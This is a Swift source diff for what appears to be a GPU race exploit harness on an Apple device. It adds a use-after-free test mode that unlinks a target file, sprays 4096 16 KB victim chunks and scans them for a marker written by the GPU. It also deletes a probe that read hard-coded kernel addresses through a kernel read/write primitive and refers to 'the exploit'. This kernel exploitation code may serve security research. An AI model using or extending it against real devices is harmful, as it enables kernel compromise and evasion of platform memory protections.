@@ -430,6 +430,10 @@ final class GPURaceHarness: ObservableObject {
     // host allocates a victim pool and scans it for the marker.
     func runUAFFreed() { runUAF(mode: 1) }
 
+    // B1.1: target is a host-controlled file the host never maps; after the
+    // client dies the host unlinks it and allocates 16 KB victim chunks.
+    func runUAFB11() { runUAF(mode: 3) }
+
     private func runUAF(mode: UInt32) {
         guard !running else { return }
         running = true
@@ -451,6 +455,7 @@ final class GPURaceHarness: ObservableObject {
         emit("mode \(mode) gate \(gatePath)")
 
         var sharedTarget: UnsafeMutableRawPointer? = nil
+        var fileTargetPath: String? = nil
         if mode == 0 {
             guard let tp = appGroupTargetFile() else {
                 emit("ERROR: no target path")
@@ -464,6 +469,18 @@ final class GPURaceHarness: ObservableObject {
             gpu_canary_reset(tb)
             sharedTarget = tb
             emit("target \(tp) shared")
+        } else if mode == 3 {
+            guard let tp = appGroupTargetFile() else {
+                emit("ERROR: no target path")
+                gpu_canary_unmap(gate); running = false; return
+            }
+            unlink(tp)
+            guard createTargetFile(tp) else {
+                emit("ERROR: target create failed \(tp)")
+                gpu_canary_unmap(gate); running = false; return
+            }
+            fileTargetPath = tp
+            emit("target \(tp) file (host unmapped; will unlink)")
         } else {
             emit("target anonymous; freed at client death")
         }
@@ -529,6 +546,9 @@ final class GPURaceHarness: ObservableObject {
 
             let poolSize = 64 * 1024 * 1024
             var pool: UnsafeMutableRawPointer? = nil
+            let chunkSize = Int(GPU_CANARY_BYTES)
+            let chunkCount = 4096
+            var chunks: [UnsafeMutableRawPointer] = []
             if mode == 1 {
                 pool = mmap(nil, poolSize, PROT_READ | PROT_WRITE,
                             MAP_PRIVATE | MAP_ANON, -1, 0)
@@ -538,6 +558,21 @@ final class GPURaceHarness: ObservableObject {
                 } else {
                     self.emit("ERROR: victim pool mmap failed")
                 }
+            } else if mode == 3 {
+                if let tp = fileTargetPath {
+                    let ready = gpu_canary_get(gate, 2)
+                    self.emit("target_ready gate=0x\(String(ready, radix: 16))")
+                    unlink(tp)
+                }
+                chunks.reserveCapacity(chunkCount)
+                for _ in 0..<chunkCount {
+                    if let p = mmap(nil, chunkSize, PROT_READ | PROT_WRITE,
+                                    MAP_PRIVATE | MAP_ANON, -1, 0) {
+                        memset(p, 0x41, chunkSize)
+                        chunks.append(p)
+                    }
+                }
+                self.emit("chunk pool \(chunks.count) x 16 KB")
             }
 
             // Keep the gate spin short; 2 s+ trips the GPU firmware lockup.
@@ -569,6 +604,27 @@ final class GPURaceHarness: ObservableObject {
                 } else {
                     self.emit("VERDICT: NO TARGET WRITE — split-buffer path failed")
                 }
+            } else if mode == 3 {
+                var foundAt = -1
+                for (i, p) in chunks.enumerated() {
+                    let words = p.bindMemory(to: UInt32.self, capacity: chunkSize / 4)
+                    for j in 0..<(chunkSize / 4) {
+                        if words[j] == 0xdeadbeef {
+                            foundAt = i * chunkSize + j * 4
+                            break
+                        }
+                    }
+                    if foundAt >= 0 { break }
+                }
+                let ready = gpu_canary_get(gate, 2)
+                self.emit("RESULT started=\(started) done=\(done) timeout=\(timeout) helper_exit=\(exitCode) target_ready=0x\(String(ready, radix: 16)) marker_in_chunks=\(foundAt >= 0 ? 1 : 0) at=\(foundAt)")
+                if foundAt >= 0 {
+                    self.emit("VERDICT: UAF FIRED — GPU wrote into a post-death 16 KB victim chunk at +\(foundAt)")
+                } else if done == 0 {
+                    self.emit("VERDICT: INCONCLUSIVE — kernel did not complete (GPU reset/lockup)")
+                } else {
+                    self.emit("VERDICT: NO UAF MARKER — target pages retained/pinned or not reused")
+                }
             } else {
                 var found = false
                 var foundAt = -1
@@ -594,6 +650,7 @@ final class GPURaceHarness: ObservableObject {
             }
 
             if let p = pool { munmap(p, poolSize) }
+            for p in chunks { munmap(p, chunkSize) }
             if let t = sharedTarget { gpu_canary_unmap(t) }
             if lockFd >= 0 { close(lockFd) }
             gpu_canary_unmap(gate)
@@ -601,40 +658,15 @@ final class GPURaceHarness: ObservableObject {
         }
     }
 
-    // Parallel hardening feasibility probe: can the kernel R/W read the
-    // SPTM image/context table at all? If it panics, SPTM memory is isolated.
-    func probeSPTM() {
-        guard !running else { return }
-        running = true
-        lines.removeAll()
-        emit("SPTM probe: kernel R/W ...")
-
-        let mgr = laramgr.shared
-        guard mgr.dsready else {
-            emit("SPTM probe: kernel R/W not ready — run the exploit first")
-            running = false
-            return
+    private func createTargetFile(_ path: String) -> Bool {
+        var ok = false
+        path.withCString { p in
+            let fd = open(p, O_CREAT | O_RDWR, 0o644)
+            if fd < 0 { return }
+            ok = ftruncate(fd, off_t(GPU_CANARY_BYTES)) == 0
+            close(fd)
         }
-
-        let bases: [(String, UInt64)] = [
-            ("panic", 0xfffffff00eff4000),
-            ("link",  0xfffffff027004000)
-        ]
-        for (name, base) in bases {
-            let head = ds_kread64(base)
-            emit("\(name) base 0x\(String(base, radix: 16)) head=0x\(String(head, radix: 16))")
-            let gVar = base + 0x81dd0
-            let g = ds_kread64(gVar)
-            emit("\(name) G* 0x\(String(gVar, radix: 16)) -> 0x\(String(g, radix: 16))")
-            if g > 0xffff000000000000 {
-                let lock = ds_kread64(g + 0x60)
-                let desc = ds_kread64(g + 0x78)
-                let table = ds_kread64(g + 0xb0)
-                emit("\(name) G+0x60=0x\(String(lock, radix: 16)) G+0x78=0x\(String(desc, radix: 16)) G+0xb0=0x\(String(table, radix: 16))")
-            }
-        }
-        emit("SPTM probe done — if the device rebooted, SPTM memory is not kernel-readable")
-        running = false
+        return ok
     }
 
     private func appGroupTargetFile() -> String? {
